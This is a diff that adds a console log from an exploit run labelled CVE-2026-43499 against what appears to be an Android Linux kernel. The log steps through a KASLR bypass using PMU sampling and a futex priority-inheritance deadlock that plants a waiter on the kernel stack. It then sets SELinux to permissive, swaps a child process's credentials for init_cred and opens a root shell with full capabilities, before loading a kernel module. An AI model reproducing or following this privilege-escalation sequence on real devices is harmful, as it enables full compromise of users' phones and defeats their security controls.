@@ -1,0 +1,43 @@
+﻿[33m[*] [0mCVE-2026-43499 Exploit Engine Initiated
+[33m[*] [0mTarget PID: 6024 | UID: 2000 | GID: 2000
+[33m[*] [0mparent pre-exploit: u:r:shell:s0
+[33m[*] [0mKASLR candidate slide=0x2f5bc00000 votes=256
+[33m[*] [0mKASLR PMU samples=1262 kernel_ips=995 slide=0x2f5bc00000 runtime_text=0xffffffef6bc80000
+[33m[*] [0mselinux_state candidate=0xffffffef6e456000 votes=32
+[33m[*] [0mselinux_state=0xffffffef6e456000 votes=32 window_hits=32
+[33m[*] [0mtask candidate=0xffffff804f8ac000 votes=32
+[33m[*] [0mtask=0xffffff804f8ac000 votes=32 window_hits=32
+[33m[*] [0m[T+489ms] Memory layout resolved
+[33m[*] [0mtext_base=0xffffffef6bc80000 slide=0x0000002f5bc00000
+[33m[*] [0minit_task=0xffffffef6e2ad280 selinux_st=0xffffffef6e456000
+[33m[*] [0mwrite_val=0xffffffef6e470000
+[33m[*] [0mThread Y spawned with TID 6026
+[33m[*] [0mtask candidate=0xffffff80597f1000 votes=32
+[33m[*] [0mtask=0xffffff80597f1000 votes=32 window_hits=32
+[33m[*] [0mThread X spawned
+[33m[*] [0mThread X: blocking on pi2 to form deadlock...
+[33m[*] [0mThread Y: waiting requeue on cond futex...
+[33m[*] [0mThread Y: stamping waiter into kernel stack...
+[33m[*] [0m[T+584ms] Deadlock detected, waiter armed
+[33m[*] [0m[T+600ms] Waiter settled into zero-BSS
+[33m[*] [0mk_init_cred = 0xffffffef6e2b9be8
+[33m[*] [0mForking isolated root shell process...
+[33m[*] [0mtask candidate=0xffffff804dc2e000 votes=32
+[33m[*] [0mtask=0xffffff804dc2e000 votes=32 window_hits=34
+[33m[*] [0mChild PID: 6028 | Task: 0xffffff804dc2e000 | Cred: 0x0000000000000000
+[32m[+] [0mSELinux write_trigger=1 enforce=1->0
+[32m[+] [0mSELinux permissive verified
+[32m[+] [0mChild task->cred -> init_cred
+[32m[+] [0mChild task->real_cred -> init_cred
+[32m[+] [0minit_cred uid/gid repaired to 0
+[33m[*] [0m[T+785ms] Exploit complete, waking child shell
+[33m[*] [0m[T+785ms] child woken
+[32m[+] [0m[CHILD] uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+[32m[+] [0m[CHILD] CapPrm:	0000003fffffffff
+[32m[+] [0m[CHILD] CapEff:	0000003fffffffff
+[32m[+] [0m[CHILD] CapBnd:	0000003fffffffff
+[33m[*] [0m[T+822ms] id/caps printed
+[32m[+] [0m[CHILD] root shell (KernelSU NOT loaded). Type 'exit' to leave.
+LNK_RUNTIME runtime_text=0xffffffef6bc80000 kln=0xffffffef6bf9cd7c printk=0xffffffef6bf4938c
+LNK_PATCH kln_literals=1 printk_literals=1 bytes=34888
+LNK_FINIT_MODULE rc=0 errno=0 (Success)
